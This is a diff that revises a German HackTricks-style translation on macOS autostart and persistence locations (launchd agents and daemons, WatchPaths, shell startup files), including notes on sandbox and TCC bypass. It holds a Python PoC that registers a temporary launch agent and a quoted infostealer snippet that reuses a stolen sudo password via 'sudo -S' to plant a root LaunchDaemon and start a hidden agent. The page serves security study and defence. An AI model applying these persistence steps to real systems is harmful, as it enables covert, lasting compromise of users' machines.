@@ -1,56 +1,56 @@
-# macOS-Autostart
+# <span class="translation-source-anchor" id="macos-autostart"></span><span class="translation-source-anchor" id="macos-auto-start"></span>Automatischer Start unter macOS
 
 {{#include ../banners/hacktricks-training.md}}
 
-Dieser Abschnitt basiert größtenteils auf der Blogreihe [**Beyond the good ol' LaunchAgents**](https://theevilbit.github.io/beyond/). Ziel ist es, Orte zu identifizieren, an denen das Schreiben einer Datei später zur Codeausführung führen kann, welches Ereignis die Ausführung auslöst und welche Berechtigungen erforderlich sind. Dass ein Ort vorhanden ist, beweist nicht, dass der Mechanismus aktiviert ist. Die unten aufgeführten lokalen Prüfungen wurden unter macOS 26.5.2 (5. Oktober 2026) durchgeführt; sie belegen nicht, dass sich alle macOS-Versionen gleich verhalten.
+Dieser Abschnitt basiert zu großen Teilen auf der Blogreihe [**Beyond the good ol' LaunchAgents**](https://theevilbit.github.io/beyond/). Ziel ist es, Speicherorte zu identifizieren, an denen das Schreiben einer Datei zur späteren Codeausführung führen kann, sowie das Ereignis, das die Ausführung auslöst, und die dafür erforderlichen Berechtigungen. Dass ein Speicherort vorhanden ist, beweist nicht, dass der Mechanismus aktiviert ist. Die unten erwähnten lokalen Prüfungen wurden unter macOS 26.5.2 (5. Oktober 2026) durchgeführt; sie belegen nicht, wie sich jede macOS-Version verhält.
 
 > [!NOTE]
-> „Durch Schreiben ausgelöst“ bedeutet nicht immer „wird unmittelbar nach dem Schreiben ausgeführt“. Manche Orte werden erst bei der Anmeldung, beim Start einer bestimmten Anwendung oder nach einer Benutzeraktion ausgelesen. Eine beschreibbare Payload innerhalb eines bereits konfigurierten Jobs unterscheidet sich außerdem von der Berechtigung, einen neuen Job zu registrieren. Teste eine Technik, bevor du dich darauf verlässt, in einem entbehrlichen Benutzerkonto oder einer VM.
+> „Durch Schreiben ausgelöst“ bedeutet nicht immer „wird unmittelbar nach dem Schreiben ausgeführt“. Manche Speicherorte werden erst bei der Anmeldung, beim Start einer bestimmten Anwendung oder bei einer Aktion des Benutzers gelesen. Schreibzugriff auf eine Payload innerhalb eines bereits konfigurierten Jobs ist außerdem etwas anderes als die Berechtigung, einen neuen Job zu registrieren. Teste eine Technik in einem entbehrlichen Benutzerkonto oder einer VM, bevor du dich darauf verlässt.
 
-## Sandbox-Umgehung
+## <span class="translation-source-anchor" id="sandbox-umgehung"></span>Sandbox-Bypass
 
 > [!TIP]
-> Hier findest du Startorte, die für eine **Sandbox-Umgehung** nützlich sind. Sie ermöglichen es, etwas auszuführen, indem du es einfach **in eine Datei schreibst** und auf eine sehr **gängige** **Aktion**, eine festgelegte **Zeitspanne** oder eine **Aktion wartest, die du normalerweise aus einer Sandbox heraus ausführen kannst**, ohne Root-Berechtigungen zu benötigen.
+> Hier findest du Startorte, die für einen **Sandbox-Bypass** nützlich sind: Du kannst etwas ausführen, indem du es einfach **in eine Datei schreibst** und **wartest**, bis eine sehr **häufige** **Aktion** erfolgt, eine bestimmte **Zeitspanne** vergeht oder du eine **Aktion ausführst, die du normalerweise ausführen kannst** – und zwar innerhalb einer Sandbox und ohne Root-Berechtigungen.
 
 ### Launchd
 
-- Nützlich für Sandbox-Umgehung: [✅](https://emojipedia.org/check-mark-button)
-- TCC-Umgehung: [🔴](https://emojipedia.org/large-red-circle)
+- Nützlich für einen Sandbox-Bypass: [✅](https://emojipedia.org/check-mark-button)
+- TCC-Bypass: [🔴](https://emojipedia.org/large-red-circle)
 
-#### Orte
+#### <span class="translation-source-anchor" id="orte"></span><span class="translation-source-anchor" id="locations"></span>Speicherorte
 
 - **`/Library/LaunchAgents`**
   - **Auslöser**: Benutzeranmeldung (oder explizite Registrierung)
-  - Root erforderlich
+  - Root-Berechtigungen erforderlich
 - **`/Library/LaunchDaemons`**
   - **Auslöser**: Systemstart (oder explizite Registrierung)
-  - Root erforderlich
+  - Root-Berechtigungen erforderlich
 - **`/System/Library/LaunchAgents`**
-  - **Auslöser**: Benutzeranmeldung; geschützter Apple-Systemort
+  - **Auslöser**: Benutzeranmeldung; geschützter Apple-Systemspeicherort
 - **`/System/Library/LaunchDaemons`**
-  - **Auslöser**: Systemstart; geschützter Apple-Systemort
+  - **Auslöser**: Systemstart; geschützter Apple-Systemspeicherort
 - **`~/Library/LaunchAgents`**
   - **Auslöser**: Erneute Anmeldung
 
-Es gibt keinen von `launchd` durchsuchten Ort namens `~/Library/LaunchDaemons`. Jobs pro Benutzer gehören in `~/Library/LaunchAgents`; das Systemverzeichnis für Daemons ist `/Library/LaunchDaemons`. Apples [Startanleitung für launchd](https://developer.apple.com/library/archive/documentation/MacOSX/Conceptual/BPSystemStartup/Chapters/CreatingLaunchdJobs.html) dokumentiert die durchsuchten Orte.
+Es gibt keinen Speicherort `~/Library/LaunchDaemons`, der von `launchd` durchsucht wird. Benutzerspezifische Jobs gehören nach `~/Library/LaunchAgents`; das Verzeichnis für System-Daemons ist `/Library/LaunchDaemons`. [Apples Anleitung zum Start mit launchd](https://developer.apple.com/library/archive/documentation/MacOSX/Conceptual/BPSystemStartup/Chapters/CreatingLaunchdJobs.html) dokumentiert die durchsuchten Speicherorte.
 
 > [!TIP]
-> Eine interessante Tatsache: **`launchd`** enthält eine eingebettete Property List im Mach-o-Abschnitt `__Text.__config`, die weitere bekannte Dienste enthält, die launchd starten muss. Außerdem können diese Dienste `RequireSuccess`, `RequireRun` und `RebootOnSuccess` enthalten, was bedeutet, dass sie ausgeführt werden und erfolgreich abgeschlossen sein müssen.
+> Interessanterweise enthält **`launchd`** eine eingebettete Property List im Mach-O-Abschnitt `__Text.__config`. Darin sind weitere bekannte Dienste aufgeführt, die launchd starten muss. Außerdem können diese Dienste `RequireSuccess`, `RequireRun` und `RebootOnSuccess` enthalten; das bedeutet, dass sie ausgeführt und erfolgreich abgeschlossen werden müssen.
 >
-> Natürlich kann sie aufgrund der Code-Signierung nicht geändert werden.
+> Wegen der Code-Signierung lässt sich dies natürlich nicht ändern.
 
-#### Beschreibung & Ausnutzung
+#### <span class="translation-source-anchor" id="description--exploitation"></span>Beschreibung und Ausnutzung
 
-**`launchd`** ist der **erste** **Prozess**, der beim Start vom OS-X-Kernel ausgeführt wird, und der letzte, der beim Herunterfahren beendet wird. Er sollte immer die **PID 1** haben. Dieser Prozess **liest und führt** die in den **ASEP**-**Plists** angegebenen Konfigurationen an folgenden Orten aus:
+**`launchd`** ist der **erste** **Prozess**, den der OX S-Kernel beim Systemstart ausführt, und der letzte, der beim Herunterfahren beendet wird. Er sollte immer die **PID 1** haben. Dieser Prozess **liest und führt** die Konfigurationen aus, die in den **ASEP**-**plists** an folgenden Speicherorten angegeben sind:
 
-- `/Library/LaunchAgents`: Vom Administrator installierte Agents pro Benutzer
+- `/Library/LaunchAgents`: Vom Administrator installierte benutzerspezifische Agents
 - `/Library/LaunchDaemons`: Vom Administrator installierte systemweite Daemons
-- `/System/Library/LaunchAgents`: Von Apple bereitgestellte Agents pro Benutzer.
+- `/System/Library/LaunchAgents`: Von Apple bereitgestellte benutzerspezifische Agents.
 - `/System/Library/LaunchDaemons`: Von Apple bereitgestellte systemweite Daemons.
 
-Wenn sich ein Benutzer anmeldet, lädt `launchd` die Plists in `~/Library/LaunchAgents` dieses Benutzers mit dessen Berechtigungen. Jobs werden entsprechend ihren Schlüsseln gestartet; allein das Laden einer Plist bedeutet nicht, dass ein Prozess sofort ausgeführt wird.
+Wenn sich ein Benutzer anmeldet, lädt `launchd` die plists in dessen `~/Library/LaunchAgents` mit den Berechtigungen dieses Benutzers. Jobs werden entsprechend ihren Schlüsseln gestartet; das bloße Laden einer plist bedeutet nicht, dass sofort ein Prozess ausgeführt wird.
 
-**Der Hauptunterschied zwischen Agents und Daemons besteht darin, dass Agents geladen werden, wenn sich der Benutzer anmeldet, während Daemons beim Systemstart geladen werden** (denn es gibt Dienste wie ssh, die ausgeführt werden müssen, bevor ein Benutzer auf das System zugreift). Agents können außerdem eine GUI verwenden, während Daemons im Hintergrund laufen müssen.
+Der **Hauptunterschied zwischen Agents und Daemons besteht darin, dass Agents bei der Anmeldung eines Benutzers geladen werden und Daemons beim Systemstart** (da Dienste wie ssh ausgeführt werden müssen, bevor ein Benutzer auf das System zugreift). Außerdem können Agents eine grafische Benutzeroberfläche verwenden, während Daemons im Hintergrund laufen müssen.
 
 ```xml
 <?xml version="1.0" encoding="UTF-8"?>
@@ -77,13 +77,13 @@ Wenn sich ein Benutzer anmeldet, lädt `launchd` die Plists in `~/Library/Launch
 </plist>
 ```
 
-Jedes Element von `ProgramArguments` ist ein separates Argument; `launchd` interpretiert keine einzelne Zeichenfolge als Shell-Befehl. Das korrigierte Beispiel oben lässt sich mit `plutil -lint /path/to/example.plist` auf Syntax prüfen, ohne es zu laden. Siehe den lokalen Eintrag `man launchd.plist` zu `ProgramArguments`, `RunAtLoad` und `KeepAlive`.
+Jedes `ProgramArguments`-Element ist ein separates Argument; `launchd` interpretiert keinen einzelnen String als Shell-Befehl. Das korrigierte Beispiel oben lässt sich mit `plutil -lint /path/to/example.plist` auf seine Syntax prüfen, ohne es zu laden. Siehe den lokalen `man launchd.plist`-Eintrag für `ProgramArguments`, `RunAtLoad` und `KeepAlive`.
 
-#### Dateiereignis-Trigger in vorhandenen Jobs
+#### <span class="translation-source-anchor" id="dateiereignis-trigger-in-vorhandenen-jobs"></span><span class="translation-source-anchor" id="file-event-triggers-in-existing-jobs"></span>Dateiereignis-Trigger in bestehenden Jobs
 
-Ein **bereits geladener** Agent oder Daemon kann `WatchPaths` verwenden, um beim Ändern eines angegebenen Pfads zu starten. `QueueDirectories` startet einen Job, solange ein Verzeichnis nicht leer ist; `StartOnMount` startet ihn beim Einbinden eines Volumes. [Apples launchd-Anleitung](https://developer.apple.com/library/archive/documentation/MacOSX/Conceptual/BPSystemStartup/Chapters/CreatingLaunchdJobs.html#//apple_ref/doc/uid/10000172i-CH2-SW9) enthält Beispiele für `WatchPaths` und `QueueDirectories`. Ein Schreibvorgang in eine überwachte Datei löst den **bereits konfigurierten Job** aus; beliebige Codeausführung ist dadurch nur möglich, wenn der Schreibende auch die ausführbare Datei, das Skript oder die vom Job interpretierten Daten kontrollieren kann. Eine neue plist-Datei an einem Ort zu schreiben, der nicht überwacht oder registriert ist, lädt sie nicht.
+Ein **bereits geladener** Agent oder Daemon kann `WatchPaths` verwenden, um zu starten, wenn sich ein angegebener Pfad ändert. `QueueDirectories` startet einen Job, solange ein Verzeichnis nicht leer ist; `StartOnMount` startet beim Einhängen eines Volumes. [Apples launchd-Leitfaden](https://developer.apple.com/library/archive/documentation/MacOSX/Conceptual/BPSystemStartup/Chapters/CreatingLaunchdJobs.html#//apple_ref/doc/uid/10000172i-CH2-SW9) enthält Beispiele für `WatchPaths` und `QueueDirectories`. Ein Schreibvorgang in eine überwachte Datei löst den **bereits konfigurierten Job** aus; er ermöglicht nur dann die Ausführung beliebigen Codes, wenn die schreibende Person auch die ausführbare Datei, das Skript oder die vom Job interpretierten Daten kontrollieren kann. Das bloße Schreiben einer neuen plist außerhalb eines durchsuchten oder registrierten Speicherorts lädt sie nicht.
 
-Dieses selbstbereinigende PoC registriert einen **temporären User-Agent** mit eindeutigem Namen, ändert nur die eigene überwachte Datei und entfernt den Agenten. Es wurde erfolgreich unter macOS 26.5.2 ohne Abmeldung oder Neustart ausgeführt:
+Dieser PoC mit automatischer Bereinigung registriert einen eindeutig benannten **temporären Benutzer-Agenten**, ändert nur seine eigene überwachte Datei und entfernt den Agenten anschließend. Er wurde unter macOS 26.5.2 ohne Abmeldung oder Neustart erfolgreich ausgeführt:
 
 ```python
 import os, pathlib, plistlib, subprocess, tempfile, time, uuid
@@ -113,15 +113,15 @@ with tempfile.TemporaryDirectory(prefix="ht-watch-") as root:
         subprocess.run(["launchctl", "bootout", f"{target}/{label}"], check=True)
 ```
 
-Der lokale Lauf gab `watch fired: True` aus, und `bootout` war erfolgreich. `launchctl bootstrap` wird hier nur innerhalb des isolierten PoC verwendet; für einen bereits geladenen Job ist es **nicht** erforderlich. Um einen vorhandenen Job sicher zu prüfen, lies seine plist und den aufgelösten Pfad aus `ProgramArguments` aus und prüfe, ob die betreffende ausführbare Datei oder interpretierte Datei beschreibbar ist, ohne sie zu verändern.
+Der lokale Lauf gab `watch fired: True` aus, und `bootout` war erfolgreich. `launchctl bootstrap` wird hier nur innerhalb des isolierten PoC verwendet; es wird für einen bereits geladenen Job **nicht** benötigt. Um einen bestehenden Job sicher zu prüfen, lies seine plist und den aufgelösten `ProgramArguments`-Pfad und prüfe dann, ob die betreffende ausführbare oder interpretierte Datei beschreibbar ist, ohne sie zu verändern.
 
-In manchen Fällen muss ein **Agent vor der Benutzeranmeldung ausgeführt werden**. Diese werden **PreLoginAgents** genannt. Das ist beispielsweise nützlich, um beim Anmelden unterstützende Technologie bereitzustellen. Sie sind auch unter `/Library/LaunchAgents` zu finden (siehe [**hier**](https://github.com/HelmutJ/CocoaSampleCode/tree/master/PreLoginAgents) ein Beispiel).
+Es gibt Fälle, in denen ein **Agent vor der Anmeldung des Benutzers ausgeführt werden muss**. Solche Agents heißen **PreLoginAgents**. Das ist beispielsweise nützlich, um bei der Anmeldung assistive Technologien bereitzustellen. Sie sind auch unter `/Library/LaunchAgents` zu finden (ein Beispiel findest du [**hier**](https://github.com/HelmutJ/CocoaSampleCode/tree/master/PreLoginAgents)).
 
 > [!TIP]
-> Neue Konfigurationsdateien für Daemons oder Agents werden **nach dem nächsten Neustart oder mit** `launchctl load <target.plist>` **geladen**. Es ist **auch möglich, .plist-Dateien ohne diese Erweiterung zu laden** mit `launchctl -F <file>` (diese plist-Dateien werden jedoch nach einem Neustart nicht automatisch geladen).\
-> Es ist auch möglich, sie mit `launchctl unload <target.plist`> **zu entladen** (der dadurch angegebene Prozess wird beendet),
+> Neue Konfigurationsdateien für Daemons oder Agents werden **nach dem nächsten Neustart oder mit** `launchctl load <target.plist>` geladen. Es ist **auch möglich, .plist-Dateien ohne diese Erweiterung zu laden**, und zwar mit `launchctl -F <file>` (diese plist-Dateien werden nach einem Neustart allerdings nicht automatisch geladen).\
+> Auch das **Entladen** mit `launchctl unload <target.plist>` ist möglich (der Prozess, auf den die Datei verweist, wird beendet),
 >
-> Um **sicherzustellen**, dass **nichts** (wie etwa eine Überschreibung) **verhindert**, dass ein **Agent** oder **Daemon** **ausgeführt wird**, führe Folgendes aus: `sudo launchctl load -w /System/Library/LaunchDaemons/com.apple.smdb.plist`
+> Um **sicherzustellen**, dass **nichts** (wie ein Override) die **Ausführung** eines **Agents** oder **Daemons** **verhindert**, führe Folgendes aus: `sudo launchctl load -w /System/Library/LaunchDaemons/com.apple.smdb.plist`
 
 Liste alle Agents und Daemons auf, die vom aktuellen Benutzer geladen wurden:
 
@@ -129,14 +129,14 @@ Liste alle Agents und Daemons auf, die vom aktuellen Benutzer geladen wurden:
 launchctl list
 ```
 
-#### Beispiel für eine bösartige LaunchDaemon-Kette (wiederverwendetes Passwort)
+#### <span class="translation-source-anchor" id="beispiel-für-eine-bösartige-launchdaemon-kette-wiederverwendetes-passwort"></span><span class="translation-source-anchor" id="example-malicious-launchdaemon-chain-password-reuse"></span>Beispiel für eine bösartige LaunchDaemon-Kette (Wiederverwendung eines Passworts)
 
-Ein aktueller macOS-Infostealer verwendete ein **abgefangenes sudo-Passwort**, um einen User Agent und einen LaunchDaemon mit Root-Rechten einzurichten:<sup>[[1]](#references)</sup>
+Ein aktueller macOS-Infostealer verwendete ein **abgegriffenes sudo-Passwort** erneut, um einen Benutzer-Agenten und einen Root-LaunchDaemon abzulegen:<sup>[[1]](#references)</sup>
 
-- Die Agent-Schleife nach `~/.agent` schreiben und ausführbar machen.
-- Eine plist unter `/tmp/starter` erstellen, die auf diesen Agent verweist.
-- Das gestohlene Passwort mit `sudo -S` wiederverwenden, um die plist nach `/Library/LaunchDaemons/com.finder.helper.plist` zu kopieren, `root:wheel` festzulegen und sie mit `launchctl load` zu laden.
-- Den Agent still mit `nohup ~/.agent >/dev/null 2>&1 &` starten, um die Ausgabe abzukoppeln.
+- Die Agent-Schleife in `~/.agent` schreiben und ausführbar machen.
+- Eine plist in `/tmp/starter` erzeugen, die auf diesen Agenten verweist.
+- Das gestohlene Passwort mit `sudo -S` erneut verwenden, um die plist nach `/Library/LaunchDaemons/com.finder.helper.plist` zu kopieren, `root:wheel` zu setzen und sie mit `launchctl load` zu laden.
+- Den Agenten unbemerkt über `nohup ~/.agent >/dev/null 2>&1 &` starten, um die Ausgabe abzukoppeln.
 
 ```bash
 printf '%s\n' "$pw" | sudo -S cp /tmp/starter /Library/LaunchDaemons/com.finder.helper.plist
@@ -145,74 +145,74 @@ printf '%s\n' "$pw" | sudo -S launchctl load /Library/LaunchDaemons/com.finder.h
 nohup "$HOME/.agent" >/dev/null 2>&1 &
 ```
 > [!WARNING]
-> Eine Daemon-plist in `/Library/LaunchDaemons` wird nicht dadurch sicher, dass sie einem Benutzer gehört. `launchd` erfordert für Systemjobs geeignete Eigentums- und Berechtigungsverhältnisse und kann eine unsichere plist ablehnen. Ein Daemon im Besitz von root läuft normalerweise als root, sofern seine Konfiguration kein anderes Konto auswählt. Prüfe den `UserName`, `GroupName`, die Eigentumsverhältnisse und die `launchctl`-Diagnosen des Jobs; leite die Ausführungsidentität nicht allein aus dem Namen des Eigentümers der plist ab.
+> Eine in `/Library/LaunchDaemons` abgelegte Daemon-Plist wird nicht dadurch sicher, dass sie einem Benutzer gehört. `launchd` verlangt für Systemjobs geeignete Eigentumsverhältnisse und Berechtigungen und kann eine unsichere Plist ablehnen. Ein Daemon, der root gehört, läuft normalerweise als root, sofern seine Konfiguration kein anderes Konto auswählt. Prüfe `UserName`, `GroupName`, Eigentumsverhältnisse und die Diagnosemeldungen von `launchctl` für den Job; leite die Ausführungsidentität nicht allein vom Namen des Plist-Eigentümers ab.
 
-#### Weitere Informationen zu launchd
+#### <span class="translation-source-anchor" id="more-info-about-launchd"></span>Weitere Informationen zu launchd
 
-**`launchd`** ist der **erste** User-Mode-Prozess, der vom **Kernel** gestartet wird. Der Prozessstart muss **erfolgreich** sein und der Prozess **darf nicht beendet werden oder abstürzen**. Er ist sogar gegen einige **Kill-Signale geschützt**.
+**`launchd`** ist der **erste** Prozess im Benutzermodus, der vom **Kernel** gestartet wird. Der Prozessstart muss **erfolgreich** sein, und der Prozess **darf weder beendet werden noch abstürzen**. Er ist sogar **geschützt** gegen einige **Kill-Signale**.
 
-Zu den ersten Aufgaben von `launchd` gehört es, alle **Daemons** zu **starten**, etwa:
+Eine der ersten Aufgaben von `launchd` besteht darin, alle **Daemons** zu **starten**, beispielsweise:
 
-- **Timer-Daemons**, die anhand der Ausführungszeit geplant werden:
-  - `com.apple.atrun.plist` ruft `/usr/libexec/atrun` mit `StartInterval = 30` Sekunden in macOS 26.5.2 auf; der effektive Aktivierungsstatus kann vom `Disabled`-Schlüssel der plist abweichen, da launchd Overrides separat speichert.
-  - `com.vix.cron.plist` ruft `/usr/sbin/cron` auf, solange `/usr/lib/cron/tabs` Jobs enthält. `com.apple.systemstats.daily` ist ein anderer geplanter Dienst und nicht der cron-Daemon.
-- **Netzwerk-Daemons**, wie:
-  - `org.cups.cups-lpd`: Lauscht über TCP (`SockType: stream`) mit `SockServiceName: printer`
-    - SockServiceName muss entweder ein Port oder ein Dienst aus `/etc/services` sein
-  - `com.apple.xscertd.plist`: Lauscht über TCP auf Port 1640
-- **Pfad-Daemons**, die ausgeführt werden, wenn sich ein angegebener Pfad ändert:
+- **Zeitgesteuerte Daemons**, die zu bestimmten Zeiten ausgeführt werden:
+  - `com.apple.atrun.plist` ruft unter macOS 26.5.2 `/usr/libexec/atrun` mit `StartInterval = 30` Sekunden auf; sein tatsächlich aktivierter Status kann vom Schlüssel `Disabled` in der Plist abweichen, da launchd Overrides separat speichert.
+  - `com.vix.cron.plist` ruft `/usr/sbin/cron` auf, solange `/usr/lib/cron/tabs` Jobs enthält. `com.apple.systemstats.daily` ist ein anderer geplanter Dienst, nicht der cron-Daemon.
+- **Netzwerk-Daemons** wie:
+  - `org.cups.cups-lpd`: Lauscht auf TCP (`SockType: stream`) mit `SockServiceName: printer`
+    - SockServiceName muss entweder ein Port oder ein Dienst aus `/etc/services` sein.
+  - `com.apple.xscertd.plist`: Lauscht auf TCP-Port 1640
+- **Pfad-Daemons**, die ausgeführt werden, wenn sich ein bestimmter Pfad ändert:
   - `com.apple.postfix.master`: Überwacht den Pfad `/etc/postfix/aliases`
-- **IOKit-Benachrichtigungs-Daemons**:
+- **Daemons für IOKit-Benachrichtigungen**:
   - `com.apple.xartstorageremoted`: `"com.apple.iokit.matching" => { "com.apple.device-attach" => { "IOMatchLaunchStream" => 1 ...`
 - **Mach-Port:**
-  - `com.apple.xscertd-helper.plist`: Im Eintrag `MachServices` ist der Name `com.apple.xscertd.helper` angegeben
+  - `com.apple.xscertd-helper.plist`: Gibt im Eintrag `MachServices` den Namen `com.apple.xscertd.helper` an
 - **UserEventAgent:**
-  - Dies unterscheidet sich vom vorherigen Punkt. Dabei lässt launchd Apps als Reaktion auf bestimmte Ereignisse starten. In diesem Fall ist jedoch nicht `launchd`, sondern `/usr/libexec/UserEventAgent` die beteiligte Haupt-Binary. Sie lädt Plugins aus dem durch SIP geschützten Ordner /System/Library/UserEventPlugins/, wobei jedes Plugin seinen Initializer im Schlüssel `XPCEventModuleInitializer` angibt oder bei älteren Plugins im Dict `CFPluginFactories` unter dem Schlüssel `FB86416D-6164-2070-726F-70735C216EC0` seiner `Info.plist`.
+  - Dieser unterscheidet sich vom vorherigen. Er veranlasst launchd, Apps als Reaktion auf ein bestimmtes Ereignis zu starten. In diesem Fall ist das beteiligte Haupt-Binary jedoch nicht `launchd`, sondern `/usr/libexec/UserEventAgent`. Er lädt Plugins aus dem durch SIP geschützten Ordner /System/Library/UserEventPlugins/, wobei jedes Plugin seinen Initialisierer im Schlüssel `XPCEventModuleInitializer` angibt oder, bei älteren Plugins, im Dictionary `CFPluginFactories` unter dem Schlüssel `FB86416D-6164-2070-726F-70735C216EC0` seiner `Info.plist`.
 
-### Shell-Startdateien
+### <span class="translation-source-anchor" id="shell-startup-files"></span>Shell-Startdateien
 
-Writeup: [https://theevilbit.github.io/beyond/beyond_0001/](https://theevilbit.github.io/beyond/beyond_0001/)<sup>[[2]](#references)</sup>\
-Writeup (xterm): [https://theevilbit.github.io/beyond/beyond_0018/](https://theevilbit.github.io/beyond/beyond_0018/)<sup>[[3]](#references)</sup>
+Ausführliche Beschreibung: [https://theevilbit.github.io/beyond/beyond_0001/](https://theevilbit.github.io/beyond/beyond_0001/)<sup>[[2]](#references)</sup>\
+Ausführliche Beschreibung (xterm): [https://theevilbit.github.io/beyond/beyond_0018/](https://theevilbit.github.io/beyond/beyond_0018/)<sup>[[3]](#references)</sup>
 
-- Nützlich zum Umgehen der Sandbox: [✅](https://emojipedia.org/check-mark-button)
-- TCC Bypass: [✅](https://emojipedia.org/check-mark-button)
-  - Dafür musst du jedoch eine App mit einem TCC Bypass finden, die eine Shell ausführt, welche diese Dateien lädt
+- Nützlich zur Umgehung der Sandbox: [✅](https://emojipedia.org/check-mark-button)
+- TCC-Umgehung: [✅](https://emojipedia.org/check-mark-button)
+  - Dafür musst du allerdings eine App mit einer TCC-Umgehung finden, die eine Shell ausführt, welche diese Dateien lädt.
 
-#### Speicherorte
+#### <span class="translation-source-anchor" id="locations-1"></span>Speicherorte
 
-- **`~/.zshenv`** (oder eine neuere kompilierte Datei **`~/.zshenv.zwc`**)
-  - **Auslöser**: Jeder gewöhnliche zsh-Aufruf, einschließlich eines nichtinteraktiven `zsh -c`; `zsh -f` überspringt Benutzer-Startdateien.
+- **`~/.zshenv`** (oder eine neuere kompilierte **`~/.zshenv.zwc`**)
+  - **Auslöser**: Jeder gewöhnliche zsh-Aufruf, einschließlich eines nicht interaktiven `zsh -c`; `zsh -f` überspringt die Startdateien des Benutzers.
 - **`~/.zshrc`**
-  - **Auslöser**: Eine interaktive zsh wird gestartet.
+  - **Auslöser**: Start einer interaktiven zsh.
 - **`~/.zprofile`, `~/.zlogin`**
-  - **Auslöser**: Eine Login-zsh wird gestartet; diese Dateien werden jeweils vor und nach `.zshrc` gelesen.
+  - **Auslöser**: Start einer Login-zsh; diese Dateien werden vor beziehungsweise nach `.zshrc` gelesen.
 - **`/etc/zshenv`, `/etc/zprofile`, `/etc/zshrc`, `/etc/zlogin`**
-  - **Auslöser**: Ein Terminal mit zsh öffnen
-  - Root erforderlich
+  - **Auslöser**: Öffnen eines Terminals mit zsh
+  - Root-Rechte erforderlich
 - **`~/.zlogout`**
-  - **Auslöser**: Eine Login-zsh wird normal beendet, nicht bei jedem Terminal- oder Shell-Ende.
+  - **Auslöser**: Eine Login-zsh wird regulär beendet; dies gilt nicht für jedes Beenden eines Terminals oder einer Shell.
 - **`/etc/zlogout`**
-  - **Auslöser**: Ein Terminal mit zsh beenden
-  - Root erforderlich
+  - **Auslöser**: Beenden eines Terminals mit zsh
+  - Root-Rechte erforderlich
 - Möglicherweise weitere in: **`man zsh`**
 - **`~/.bashrc`**
-  - **Auslöser**: Eine interaktive **Nicht-Login**-Bash starten. Eine interaktive Login-Bash liest sie nur, wenn eine Login-Datei sie explizit einbindet.
+  - **Auslöser**: Eine interaktive **Nicht-Login**-Bash starten. Eine interaktive Login-Bash liest sie nur, wenn eine Login-Datei sie ausdrücklich einbindet.
 - **`~/.bash_profile`, `~/.bash_login`, `~/.profile`**
-  - **Auslöser**: Eine Login-Bash starten; die erste lesbare Datei in dieser Reihenfolge wird ausgeführt. `~/.profile` wird übersprungen, wenn eine der beiden vorherigen Dateien existiert.
+  - **Auslöser**: Start einer Login-Bash; die erste lesbare Datei in dieser Reihenfolge wird ausgeführt. `~/.profile` wird übersprungen, wenn eine der beiden vorherigen Dateien vorhanden ist.
 - **`/etc/profile`**
-  - **Auslöser**: Eine Login-Bash starten; zum Ändern ist root erforderlich.
+  - **Auslöser**: Start einer Login-Bash; für Änderungen daran sind Root-Rechte erforderlich.
 - **`~/.tcshrc`** oder, falls nicht vorhanden, **`~/.cshrc`**
-  - **Auslöser**: `tcsh` starten, einschließlich eines nichtinteraktiven `tcsh -c` auf diesem Mac. Der Benutzer muss tatsächlich `tcsh` aufrufen; es ist nicht die standardmäßige macOS-Shell.
+  - **Auslöser**: Start von `tcsh`, einschließlich eines nicht interaktiven `tcsh -c` auf diesem Mac. Der Benutzer muss `tcsh` tatsächlich aufrufen; es ist nicht die standardmäßige macOS-Shell.
 - **`~/.login`**
-  - **Auslöser**: Eine Login-`tcsh` nach ihrer rc-Datei starten.
+  - **Auslöser**: Start einer Login-`tcsh` nach ihrer rc-Datei.
 - `~/.xinitrc`, `~/.xserverrc`, `/opt/X11/etc/X11/xinit/xinitrc.d/`
-  - **Auslöser**: Soll mit xterm ausgelöst werden, aber xterm **ist nicht installiert** und auch nach der Installation wird dieser Fehler ausgegeben: xterm: `DISPLAY is not set`<sup>[[3]](#references)</sup>
+  - **Auslöser**: Sollten bei xterm ausgelöst werden, aber es **ist nicht installiert**, und selbst nach der Installation wird dieser Fehler ausgegeben: xterm: `DISPLAY is not set`<sup>[[3]](#references)</sup>
 
-#### Beschreibung & Exploitation
+#### <span class="translation-source-anchor" id="beschreibung--exploitation"></span><span class="translation-source-anchor" id="description--exploitation-1"></span>Beschreibung und Ausnutzung
 
-Beim Starten einer Shell-Umgebung wie `zsh` oder `bash` werden **bestimmte Startdateien ausgeführt**. macOS verwendet derzeit `/bin/zsh` als Standard-Shell. Ob Terminal oder SSH eine Login- oder interaktive Shell startet, hängt von der jeweiligen Konfiguration ab; gehe nicht davon aus, dass in jeder Sitzung alle oben genannten Dateien ausgeführt werden. `bash` und `sh` sind zwar ebenfalls in macOS vorhanden, müssen aber explizit aufgerufen werden, um sie zu verwenden.<sup>[[2]](#references)</sup> Die [Referenz zu zsh-Startdateien](https://zsh.sourceforge.io/Doc/Release/Files.html) beschreibt die Reihenfolge, den `ZDOTDIR`-Override und die `.zwc`-Regel.
+Beim Start einer Shell-Umgebung wie `zsh` oder `bash` werden **bestimmte Startdateien ausgeführt**. macOS verwendet derzeit `/bin/zsh` als Standardshell. Ob Terminal oder SSH eine Login- oder interaktive Shell startet, hängt von ihrer Konfiguration ab; gehe nicht davon aus, dass jede der oben genannten Dateien in jeder Sitzung ausgeführt wird. `bash` und `sh` sind zwar ebenfalls unter macOS vorhanden, müssen für ihre Verwendung aber ausdrücklich aufgerufen werden.<sup>[[2]](#references)</sup> Die [Referenz zu zsh-Startdateien](https://zsh.sourceforge.io/Doc/Release/Files.html) beschreibt die Reihenfolge, den Override `ZDOTDIR` und die Regel für `.zwc`.
 
-Das folgende schreibgeschützte Experiment verwendete ein entbehrliches `ZDOTDIR` unter macOS 26.5.2. Es zeigt, welche Benutzerdateien gelesen wurden; keine echte Shell-Startdatei wurde geändert:
+Das folgende schreibgeschützte Experiment verwendete unter macOS 26.5.2 ein temporäres `ZDOTDIR`. Es zeigt, welche Benutzerdateien gelesen wurden; keine echte Shell-Startdatei wurde verändert:
 
 ```bash
 lab=$(mktemp -d)
@@ -227,34 +227,34 @@ done
 rm -r "$lab"
 ```
 
-Die beobachtete Reihenfolge war `-c`: `zshenv`; `-ic`: `zshenv zshrc`; `-lc`: `zshenv zprofile zlogin`; `-lic`: `zshenv zprofile zshrc zlogin zlogout`. `ZDOTDIR` muss bereits auf das alternative Verzeichnis zeigen; Dateien einfach in einem beliebigen Verzeichnis abzulegen, reicht nicht aus.
